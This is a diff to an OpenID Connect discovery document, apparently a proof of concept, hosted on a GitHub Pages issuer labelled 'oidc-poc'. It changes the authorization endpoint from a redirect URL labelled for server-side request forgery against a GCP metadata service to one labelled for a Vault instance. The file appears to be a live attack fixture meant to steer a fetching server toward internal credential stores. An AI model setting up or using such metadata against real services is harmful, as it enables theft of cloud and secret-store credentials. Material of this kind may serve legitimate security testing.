@@ -1,6 +1,6 @@
 {
   "issuer": "https://ph5i.github.io/oidc-poc-1796848647",
-  "authorization_endpoint": "https://p.0xy.us/r/ssrf-gcp-meta",
+  "authorization_endpoint": "https://p.0xy.us/r/ssrf-vault-https",
   "token_endpoint": "https://ph5i.github.io/oidc-poc-1796848647/token",
   "userinfo_endpoint": "https://ph5i.github.io/oidc-poc-1796848647/userinfo",
   "jwks_uri": "https://ph5i.github.io/oidc-poc-1796848647/.well-known/jwks.json",
